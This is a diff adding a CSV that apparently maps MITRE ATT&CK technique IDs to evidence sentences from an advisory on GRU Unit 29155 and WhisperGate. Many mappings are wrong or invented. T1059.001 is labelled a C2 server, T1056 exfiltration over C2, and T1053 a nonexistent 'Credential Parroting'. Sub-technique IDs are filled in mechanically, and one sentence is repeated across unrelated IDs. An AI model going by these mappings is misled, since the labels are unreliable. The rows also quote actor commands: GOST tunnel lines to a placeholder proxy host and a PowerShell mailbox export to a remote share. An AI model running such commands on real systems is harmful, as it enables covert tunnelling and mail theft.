@@ -1,0 +1,61 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1059.001,Command and Control (C2) Server,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1059,Command and Control (C2) Server,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1056,Exfiltration Over Command and Control (C2) Channel,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1056.001,Exfiltration Over Command and Control (C2) Channel,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1056.002,Exfiltration Over Command and Control (C2) Channel,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1056.003,Exfiltration Over Command and Control (C2) Channel,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1056.004,Exfiltration Over Command and Control (C2) Channel,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1056.005,Exfiltration Over Command and Control (C2) Channel,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,False,True
+T1056.006,Exfiltration Over Command and Control (C2) Channel,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,False,True
+T1056.007,Exfiltration Over Command and Control (C2) Channel,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,False,True
+T1056.008,Exfiltration Over Command and Control (C2) Channel,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,False,True
+T1056.009,Exfiltration Over Command and Control (C2) Channel,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,False,True
+T1059.001,Domain Name System (DNS) Resolution,Unit 29155 cyber actors used Shodan to identify hosts with a specific set of vulnerabilities or device types.,1,True,False
+T1059,Domain Name System (DNS) Resolution,Unit 29155 cyber actors used Shodan to identify hosts with a specific set of vulnerabilities or device types.,1,True,False
+T1046,Network Service Scanning,"Unit 29155 cyber actors leveraged both Acunetix and Nmap to identify open ports, services, and vulnerabilities for networks.",1,True,False
+T1046.001,Network Service Scanning,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,1,False,True
+T1046.002,Network Service Scanning,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,1,False,True
+T1046.003,Network Service Scanning,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,1,False,True
+T1046.004,Network Service Scanning,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,1,False,True
+T1046.005,Network Service Scanning,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,1,False,True
+T1046.006,Network Service Scanning,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,1,False,True
+T1046.007,Network Service Scanning,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,1,False,True
+T1046.008,Network Service Scanning,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,1,False,True
+T1046.009,Network Service Scanning,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,1,False,True
+T1059.001,Command and Control - Software Component,Unit 29155 cyber actors used a Pass-the-Hash via ProxyChains.,3,True,True
+T1059,Command and Control,Cyber actors initiated a web request and executed commands via ProxyChains.,3,True,True
+T1059.002,Command and Control - Software Component,Cyber actors used Impacket for post-exploitation and lateral movement.,3,True,True
+T1059.003,Command and Control - Software Component,"Cyber actors used ntlmrelayx.py via Impacket and krbrelayx.py, which requires Impacket to function.",3,True,True
+T1059.003,Command and Control - Software Component,Cyber actors used Responder.py.,3,True,True
+T1059.003,Command and Control - Software Component,Cyber actors used su-bruteforce to brute force a selected user using the su command.,3,True,True
+T1059.003,Command and Control - Software Component,"Cyber actors used BloodHound, an open source AD reconnaissance tool that can reveal hidden relationships and identify attack paths within an AD environment.",3,True,True
+T1059.003,Command and Control - Software Component,Cyber actors used CrackMapExec via ProxyChains with SMB protocol targeting internal victim IP addresses.,3,True,True
+T1059.003,Command and Control - Software Component,"Cyber actors used LinPEAS, an open source script designed to automate the process of searching for potential privilege escalation vulnerabilities on a Linux victim.",3,True,True
+T1059.003,Command and Control - Software Component,Cyber actors used GO Simple Tunnel (GOST) (MD5: 896e0f54fc67d72d94b40d7885f10c51) for 30 days within one incident and against additional victims on various occasions.,3,True,True
+T1059.003,Command and Control - Software Component,Cyber actors used Through the Wire against a victim’s internet-facing Confluence server.,3,True,True
+T1059.003,Command and Control - Software Component,A reverse shell over HTTPS was used to communicate over listening host on port 8081.,3,True,True
+T1059.001,Command and Control (C2) Server,"the actors can then launch a Meterpreter payload, which commonly uses a reverse Transmission Control Protocol (TCP) connection to initiate communication with the threat actors’ infrastructure",4,True,False
+T1059.002,Command and Control (C2) Server,an established reverse TCP session was observed from victim to actor infrastructure via the following ports,4,True,True
+T1059.003,Command and Control (C2) Server,Use of Meterpreter and Netcat to execute reverse shells over ports such as 8081,4,True,True
+T1059.003,Command and Control (C2) Server,Use of Impacket,4,True,True
+T1059.003,Command and Control (C2) Server,Use of ProxyChains to run Nmap within the network,4,True,True
+T1059.003,Command and Control (C2) Server,ProxyChains—a tool used to route internal traffic through a series of proxies—,4,True,False
+T1059.003,Command and Control (C2) Server,The following ports used by actor infrastructure include: a. 1080 b. 1333 c. 13381 d. 13391 e. 13666 f. 13871 g. 1448 h. 1888 i. 3130 j. 3140 k. 4337 l. 50001 m. 8079,4,True,True
+T1059.003,Command and Control (C2) Server,Using the GOST open source tunneling tool (via SOCKS5 proxy) named java,4,True,True
+T1059.003,Command and Control (C2) Server,java –L socks5://127.0.0.1:13338,4,True,True
+T1059.003,Command and Control (C2) Server,java –L rtcp://0.0.0.0:13381/127.0.0.1:13338 -F socks5://{IP Address}:7896,4,True,True
+T1059.003,Command and Control (C2) Server,Modifying .php scripts to manipulate server-side operations,4,True,True
+T1059.003,Command and Control (C2) Server,Creates session,4,True,True
+T1059.001,Scheduled Task/Job: Windows,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",5,True,True
+T1059.002,Scheduled Task/Job: Unix,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",5,True,True
+T1059.003,Scheduled Task/Job: Cross-Platform,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",5,True,True
+T1059.004,Scheduled Task/Job: PowerShell,"actor infrastructure has also been used to compromise multiple mail servers and exfiltrate mail artifacts, such as email messages, using PowerShell via the following command: powershell New-MailboxExportRequest – Mailbox <resource> – FilePath `\{IP Address}\",5,True,False
+T1059.005,Scheduled Task/Job: Other,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",5,True,True
+T1059.006,Scheduled Task/Job: Unknown,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",5,True,True
+T1053,Spoofing: Credential Parroting,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",5,True,True
+T1053.001,Spoofing: Credential Parroting (Local),"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",5,False,True
+T1053.002,Spoofing: Credential Parroting (Remote),"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",5,True,True
+T1053.003,Spoofing: Credential Parroting (Network),"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",5,True,True
+T1053.004,Spoofing: Credential Parroting (Other),"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",5,False,True
+T1053.005,Spoofing: Credential Parroting (Unknown),"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",5,True,True
